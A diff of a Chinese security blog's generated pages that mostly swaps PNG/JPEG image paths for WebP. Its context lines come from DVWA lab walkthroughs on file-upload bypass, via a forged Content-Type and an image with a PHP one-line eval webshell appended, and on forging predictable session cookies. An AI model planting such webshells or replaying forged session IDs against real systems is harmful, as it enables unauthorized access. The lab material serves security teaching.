              alt="上传被拒：We can only accept JPEG or PNG images."
              
              loading="lazy" decoding="async" width="748" height="460"/>
@@ -1896,8 +1896,8 @@
 </p>
 <p>2、使用Burp Suite抓取一句话木马文件上传的包，发现上传的PHP文件类型在包里。</p>
 <p><div class="post-img-view">
-    <a data-fancybox="gallery" href="/images/blog/20251225165331838.png">
-        <img src="/images/blog/20251225165331838.png"
+    <a data-fancybox="gallery" href="/images/blog/blog-6d6a8460fa4e.webp">
+        <img src="/images/blog/blog-6d6a8460fa4e.webp"
              alt="Burp 拦截 multipart 请求，红框 filename=&ldquo;1.php&rdquo;"
              
              loading="lazy" decoding="async" width="1500" height="1145"/>
@@ -1914,8 +1914,8 @@
 </span></span></code></pre></td></tr></table>
 </div>
 </div><p><div class="post-img-view">
-    <a data-fancybox="gallery" href="/images/blog/20251225165331839.png">
-        <img src="/images/blog/20251225165331839.png"
+    <a data-fancybox="gallery" href="/images/blog/blog-92e7dabda7df.webp">
+        <img src="/images/blog/blog-92e7dabda7df.webp"
              alt="同一请求里红框标出 Content-Type 被改成 image/png"
              
              loading="lazy" decoding="async" width="1468" height="819"/>
@@ -1924,8 +1924,8 @@
 </p>
 <p>虽然我们上传的文件是PHP文件，但还是可以通过修改网页HTTP报文中文件类型，来绕过网页白名单检查。</p>
 <p><div class="post-img-view">
-    <a data-fancybox="gallery" href="/images/blog/20251225165331840.png">
-        <img src="/images/blog/20251225165331840.png"
+    <a data-fancybox="gallery" href="/images/blog/blog-16fdbca67ea5.webp">
+        <img src="/images/blog/blog-16fdbca67ea5.webp"
              alt="改包后上传成功，提示 ../../hackable/uploads/1.php successfully uploaded!"
              
              loading="lazy" decoding="async" width="757" height="463"/>
@@ -2098,8 +2098,8 @@
 </div><p>getimagesize()函数，用于获取图像文件的大小以及相关信息。该函数会检查图片文件头，如果不存在或不是一个有效的图像文件则报错。</p>
 <p>1、我们可以准备一张图片和一句话木马的文件，通过 <code>copy</code> 命令将两个文件合并成一个文件。</p>
 <p><div class="post-img-view">
-    <a data-fancybox="gallery" href="/images/blog/20251225165331841.png">
-        <img src="/images/blog/20251225165331841.png"
+    <a data-fancybox="gallery" href="/images/blog/blog-411d92b2fb28.webp">
+        <img src="/images/blog/blog-411d92b2fb28.webp"
              alt="目录里并排的 muma.php 与 muma.png（图片马）"
              
              loading="lazy" decoding="async" width="787" height="57"/>
@@ -2115,8 +2115,8 @@
 </span></span></code></pre></td></tr></table>
 </div>
 </div><p><div class="post-img-view">
-    <a data-fancybox="gallery" href="/images/blog/20251225165331842.png">
-        <img src="/images/blog/20251225165331842.png"
+    <a data-fancybox="gallery" href="/images/blog/blog-47f67eca4a27.webp">
+        <img src="/images/blog/blog-47f67eca4a27.webp"
              alt="屏幕截图 2024-06-23 155102"
              
              loading="lazy" decoding="async" width="1028" height="89"/>
@@ -2124,18 +2124,18 @@
 </div>
 </p>
 <p><div class="post-img-view">
-    <a data-fancybox="gallery" href="/images/blog/20251225165331843.png">
-        <img src="/images/blog/20251225165331843.png"
+    <a data-fancybox="gallery" href="/images/blog/blog-5979e1768347.webp">
+        <img src="/images/blog/blog-5979e1768347.webp"
              alt="010 Editor 里 muma.png 末尾追加 &lt;?php @eval($_POST［&#39;123&#39;］);?&gt;（红框）"
              
-             loading="lazy" decoding="async" width="1603" height="484"/>
+             loading="lazy" decoding="async" width="1600" height="483"/>
     </a>
 </div>
 </p>
 <p>文件上传成功</p>
 <p><div class="post-img-view">
-    <a data-fancybox="gallery" href="/images/blog/20251225165331844.png">
-        <img src="/images/blog/20251225165331844.png"
+    <a data-fancybox="gallery" href="/images/blog/blog-8c31a615c4ff.webp">
+        <img src="/images/blog/blog-8c31a615c4ff.webp"
              alt="上传 1.png 成功，提示 ../../hackable/uploads/1.png successfully uploaded!"
              
              loading="lazy" decoding="async" width="499" height="205"/>
@@ -2152,11 +2152,11 @@
 </span></span></code></pre></td></tr></table>
 </div>
 </div><p><div class="post-img-view">
-    <a data-fancybox="gallery" href="/images/blog/20251225165331845.png">
-        <img src="/images/blog/20251225165331845.png"
+    <a data-fancybox="gallery" href="/images/blog/blog-27927080bb06.webp">
+        <img src="/images/blog/blog-27927080bb06.webp"
              alt="用 file:/// 包含上传的 1.png，页面输出一堆乱码，说明 PHP 被当文本读取"
              
-             loading="lazy" decoding="async" width="1915" height="586"/>
+             loading="lazy" decoding="async" width="1600" height="490"/>
     </a>
 </div>
 </p>
@@ -2298,11 +2298,11 @@
       <pubDate>Sat, 21 Sep 2024 12:25:16 +0000</pubDate>
       <guid>https://yuexuan521.github.io/zh/posts/%E7%BD%91%E7%BB%9C%E5%AE%89%E5%85%A8-dvwa%E9%80%9A%E5%85%B3%E6%8C%87%E5%8D%97-dvwa-weak-session-ids%E5%BC%B1%E4%BC%9A%E8%AF%9D/</guid>
       <description>&lt;h2 id=&#34;dvwa-weaksessionids弱会话&#34;&gt;DVWA WeakSessionIDs（弱会话）&lt;/h2&gt;&lt;p&gt;&lt;div class=&#34;post-img-view&#34;&gt;
-    &lt;a data-fancybox=&#34;gallery&#34; href=&#34;https://yuexuan521.github.io/images/blog/20251225165536613.jpeg&#34;&gt;
-        &lt;img src=&#34;https://yuexuan521.github.io/images/blog/20251225165536613.jpeg&#34;
+    &lt;a data-fancybox=&#34;gallery&#34; href=&#34;https://yuexuan521.github.io/images/blog/blog-232c9d97d5fd.webp&#34;&gt;
+        &lt;img src=&#34;https://yuexuan521.github.io/images/blog/blog-232c9d97d5fd.webp&#34;
              alt=&#34;DVWA 标志（文章封面）&#34;
              
-             loading=&#34;eager&#34; decoding=&#34;async&#34; fetchpriority=&#34;high&#34; width=&#34;2392&#34; height=&#34;1524&#34;/&gt;
+             loading=&#34;eager&#34; decoding=&#34;async&#34; fetchpriority=&#34;high&#34; width=&#34;1600&#34; height=&#34;1019&#34;/&gt;
     &lt;/a&gt;
 &lt;/div&gt;
 &lt;/p&gt;
@@ -2347,11 +2347,11 @@
 &lt;/div&gt;
 &lt;/div&gt;&lt;p&gt;Low级别的cookie生成方式：如果 $cookie_value不存在就设为0，存在则$ cookie_value加1，最后以dvwaSession=$cookie_value呈现。&lt;/p&gt;</description>
       <content:encoded><![CDATA[<h2 id="dvwa-weaksessionids弱会话">DVWA WeakSessionIDs（弱会话）</h2><p><div class="post-img-view">
-    <a data-fancybox="gallery" href="/images/blog/20251225165536613.jpeg">
-        <img src="/images/blog/20251225165536613.jpeg"
+    <a data-fancybox="gallery" href="/images/blog/blog-232c9d97d5fd.webp">
+        <img src="/images/blog/blog-232c9d97d5fd.webp"
              alt="DVWA 标志（文章封面）"
              
-             loading="eager" decoding="async" fetchpriority="high" width="2392" height="1524"/>
+             loading="eager" decoding="async" fetchpriority="high" width="1600" height="1019"/>
     </a>
 </div>
 </p>
@@ -2397,8 +2397,8 @@
 </div><p>Low级别的cookie生成方式：如果 $cookie_value不存在就设为0，存在则$ cookie_value加1，最后以dvwaSession=$cookie_value呈现。</p>
 <p>2、使用BurpSuite抓包，如下：</p>
 <p><div class="post-img-view">
-    <a data-fancybox="gallery" href="/images/blog/20251225165536615.png">
-        <img src="/images/blog/20251225165536615.png"
+    <a data-fancybox="gallery" href="/images/blog/blog-5fe91a7dc947.webp">
+        <img src="/images/blog/blog-5fe91a7dc947.webp"
              alt="Burp 抓到的请求，红框 dvwaSession=1"
              
              loading="lazy" decoding="async" width="1373" height="481"/>
@@ -2407,8 +2407,8 @@
 </p>
 <p>每重放一次，dvwaSession值加1。</p>
 <p><div class="post-img-view">
-    <a data-fancybox="gallery" href="/images/blog/20251225165536616.png">
-        <img src="/images/blog/20251225165536616.png"
+    <a data-fancybox="gallery" href="/images/blog/blog-52d3e2d0a27b.webp">
+        <img src="/images/blog/blog-52d3e2d0a27b.webp"
              alt="下一条请求 dvwaSession=2，说明取值可以被预测"
              
              loading="lazy" decoding="async" width="1366" height="412"/>
@@ -2416,8 +2416,8 @@
 </div>
 </p>
 <p><div class="post-img-view">
-    <a data-fancybox="gallery" href="/images/blog/20251225165536617.png">
-        <img src="/images/blog/20251225165536617.png"
+    <a data-fancybox="gallery" href="/images/blog/blog-e6d43b8e4dfa.webp">
+        <img src="/images/blog/blog-e6d43b8e4dfa.webp"
              alt="请求头里 Cookie 的 dvwaSession=4（高亮）"
              
              loading="lazy" decoding="async" width="811" height="417"/>
@@ -2435,8 +2435,8 @@
 </div>
 </div><p>使用火狐浏览器的hackbarV2，粘贴URL和cookie，提交(Execute)，实现免密码登录。</p>
 <p><div class="post-img-view">
-    <a data-fancybox="gallery" href="/images/blog/20251225165536618.png">
-        <img src="/images/blog/20251225165536618.png"
+    <a data-fancybox="gallery" href="/images/blog/blog-89ee610a8ebc.webp">
+        <img src="/images/blog/blog-89ee610a8ebc.webp"
              alt="HackBar 里设置 URL 与 Cookie dvwaSession=4 重放"
              
              loading="lazy" decoding="async" width="1399" height="1171"/>
@@ -2472,8 +2472,8 @@
 </div>
 </div><p>Medium Level的cookie值由时间戳生成。抓包如下：</p>
 <p><div class="post-img-view">
-    <a data-fancybox="gallery" href="/images/blog/20251225165536619.png">
-        <img src="/images/blog/20251225165536619.png"
+    <a data-fancybox="gallery" href="/images/blog/blog-fb25e07e901d.webp">
+        <img src="/images/blog/blog-fb25e07e901d.webp"
              alt="medium 级别 dvwaSession=1715927707，实际是时间戳"
              
              loading="lazy" decoding="async" width="1367" height="416"/>
@@ -2481,8 +2481,8 @@
 </div>
 </p>
 <p><div class="post-img-view">
-    <a data-fancybox="gallery" href="/images/blog/20251225165536620.png">
-        <img src="/images/blog/20251225165536620.png"
+    <a data-fancybox="gallery" href="/images/blog/blog-48e77e96c0be.webp">
+        <img src="/images/blog/blog-48e77e96c0be.webp"
              alt="同级别再点一次 Generate，仍是时间戳形式"
              
              loading="lazy" decoding="async" width="1350" height="414"/>
@@ -2491,8 +2491,8 @@
 </p>
 <p>2、获取对应时间的时间戳，拼接到cookie中提交，即可登录成功</p>
 <p><div class="post-img-view">
-    <a data-fancybox="gallery" href="/images/blog/20251225165536621.png">
-        <img src="/images/blog/20251225165536621.png"
+    <a data-fancybox="gallery" href="/images/blog/blog-c9692ef286f4.webp">
+        <img src="/images/blog/blog-c9692ef286f4.webp"
              alt="在线时间戳转换：1715927894 对应 2024-05-17 14:38:13"
              
              loading="lazy" decoding="async" width="901" height="265"/>
@@ -2500,8 +2500,8 @@
 </div>
 </p>
 <p><div class="post-img-view">
-    <a data-fancybox="gallery" href="/images/blog/20251225165536622.png">
-        <img src="/images/blog/20251225165536622.png"
+    <a data-fancybox="gallery" href="/images/blog/blog-436263c06467.webp">
+        <img src="/images/blog/blog-436263c06467.webp"
              alt="HackBar 里把 Cookie 改成算出的时间戳"
              
              loading="lazy" decoding="async" width="1396" height="1070"/>
@@ -2545,8 +2545,8 @@
 </div>
 </div><p>cookie值的初始生成与Low level一致，对cookie值进行MD5加密后作为cookie值。抓包如下：</p>
 <p><div class="post-img-view">
-    <a data-fancybox="gallery" href="/images/blog/20251225165536623.png">
-        <img src="/images/blog/20251225165536623.png"
+    <a data-fancybox="gallery" href="/images/blog/blog-b1e62a7d0dcc.webp">
+        <img src="/images/blog/blog-b1e62a7d0dcc.webp"
              alt="high 级别 dvwaSession=c9f0f895fb98ab9159f51fd0297e236d，是 32 位 MD5"
              
              loading="lazy" decoding="async" width="1515" height="413"/>
@@ -2554,8 +2554,8 @@
 </div>
 </p>
 <p><div class="post-img-view">
-    <a data-fancybox="gallery" href="/images/blog/20251225165536624.png">
-        <img src="/images/blog/20251225165536624.png"
+    <a data-fancybox="gallery" href="/images/blog/blog-998c770fe7c3.webp">
+        <img src="/images/blog/blog-998c770fe7c3.webp"
              alt="MD5 反查该值，得到明文 8"
              
              loading="lazy" decoding="async" width="997" height="324"/>
@@ -2572,8 +2572,8 @@
 </span></span></code></pre></td></tr></table>
 </div>
 </div><p><div class="post-img-view">
-    <a data-fancybox="gallery" href="/images/blog/20251225165536625.png">
-        <img src="/images/blog/20251225165536625.png"
+    <a data-fancybox="gallery" href="/images/blog/blog-d4bd57046d8c.webp">
+        <img src="/images/blog/blog-d4bd57046d8c.webp"
              alt="MD5 工具把 0 加密成 cfcd208495d565ef66e7dff9f98764da"
              
              loading="lazy" decoding="async" width="1441" height="157"/>
@@ -2582,8 +2582,8 @@
 </p>
 <p>我的是新的页面，所以cookie值为0</p>
 <p><div class="post-img-view">
-    <a data-fancybox="gallery" href="/images/blog/20251225165536626.png">
-        <img src="/images/blog/20251225165536626.png"
+    <a data-fancybox="gallery" href="/images/blog/blog-287b55f8671b.webp">
+        <img src="/images/blog/blog-287b55f8671b.webp"
              alt="HackBar 同时带两个 dvwaSession，尝试覆盖旧值"
              
              loading="lazy" decoding="async" width="1430" height="1067"/>
